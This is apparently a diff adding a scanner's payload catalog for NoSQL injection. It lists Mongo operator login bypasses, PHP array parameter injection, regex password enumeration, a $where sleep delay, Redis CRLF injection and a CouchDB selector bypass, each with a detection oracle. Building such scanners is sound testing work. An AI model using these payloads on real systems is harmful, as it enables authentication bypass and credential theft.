@@ -1,0 +1,103 @@
+{
+  "schema_version": 2,
+  "category": "nosqli",
+  "name": "NoSQL Injection",
+  "payloads": [
+    {
+      "id": "nosqli_ne_json",
+      "payload": "{\"$ne\": null}",
+      "technique": "boolean_based",
+      "contexts": ["json_body", "plain"],
+      "severity": "high",
+      "tags": ["auth-bypass", "mongo"],
+      "oracle": {"type": "boolean_pair", "pair": "ne_null", "expected": true},
+      "pair_payload": "{\"$eq\": null}",
+      "name": "Mongo $ne null (login bypass)"
+    },
+    {
+      "id": "nosqli_gt_empty",
+      "payload": "{\"$gt\": \"\"}",
+      "technique": "boolean_based",
+      "contexts": ["json_body", "plain"],
+      "severity": "high",
+      "tags": ["auth-bypass", "mongo"],
+      "oracle": {"type": "boolean_pair", "pair": "gt_empty", "expected": true},
+      "pair_payload": "{\"$lt\": \"\"}",
+      "name": "Mongo $gt empty string"
+    },
+    {
+      "id": "nosqli_bracket_ne",
+      "payload": "[\"$ne\"]=1",
+      "technique": "boolean_based",
+      "contexts": ["query_param_bracket"],
+      "severity": "high",
+      "tags": ["parser-trick", "express"],
+      "oracle": {"type": "boolean_pair", "pair": "bracket_ne", "expected": true},
+      "pair_payload": "[\"$eq\"]=1",
+      "name": "PHP/Express bracket syntax $ne"
+    },
+    {
+      "id": "nosqli_regex_username",
+      "payload": "{\"$regex\": \"^a\"}",
+      "technique": "boolean_based",
+      "contexts": ["json_body"],
+      "severity": "medium",
+      "tags": ["enumeration", "mongo"],
+      "oracle": {"type": "boolean_pair", "pair": "regex_start", "expected": true},
+      "pair_payload": "{\"$regex\": \"^zzzz\"}",
+      "name": "Regex prefix enumeration"
+    },
+    {
+      "id": "nosqli_where_js",
+      "payload": "' && this.password.match(/^a/) && '1'=='1",
+      "technique": "boolean_based",
+      "contexts": ["string_single_quote"],
+      "severity": "high",
+      "tags": ["where-clause", "mongo"],
+      "oracle": {"type": "boolean_pair", "pair": "where_js", "expected": true},
+      "pair_payload": "' && this.password.match(/^zzzz/) && '1'=='1",
+      "name": "Mongo $where JavaScript predicate"
+    },
+    {
+      "id": "nosqli_where_sleep",
+      "payload": "' && sleep(5000) && '1'=='1",
+      "technique": "time_based",
+      "contexts": ["string_single_quote"],
+      "severity": "high",
+      "tags": ["time-delay", "where-clause"],
+      "oracle": {"type": "time_delay", "seconds": 5},
+      "name": "Mongo $where sleep"
+    },
+    {
+      "id": "nosqli_redis_proto",
+      "payload": "%0d%0aSET%20sentinel%20probe%0d%0a",
+      "technique": "boolean_based",
+      "contexts": ["plain"],
+      "severity": "medium",
+      "tags": ["redis", "crlf"],
+      "oracle": {"type": "manual"},
+      "name": "Redis RESP injection via CRLF"
+    },
+    {
+      "id": "nosqli_couch_selector",
+      "payload": "{\"selector\":{\"_id\":{\"$gt\":null}},\"limit\":1}",
+      "technique": "boolean_based",
+      "contexts": ["json_body"],
+      "severity": "high",
+      "tags": ["couchdb"],
+      "oracle": {"type": "regex", "pattern": "\"_id\"|\"selector\""},
+      "name": "CouchDB find selector bypass"
+    },
+    {
+      "id": "nosqli_array_injection",
+      "payload": "username=admin&password[$ne]=x",
+      "technique": "boolean_based",
+      "contexts": ["form"],
+      "severity": "high",
+      "tags": ["php-array", "auth-bypass"],
+      "oracle": {"type": "boolean_pair", "pair": "array_ne", "expected": true},
+      "pair_payload": "username=admin&password[$eq]=x",
+      "name": "PHP array parameter injection ($ne)"
+    }
+  ]
+}
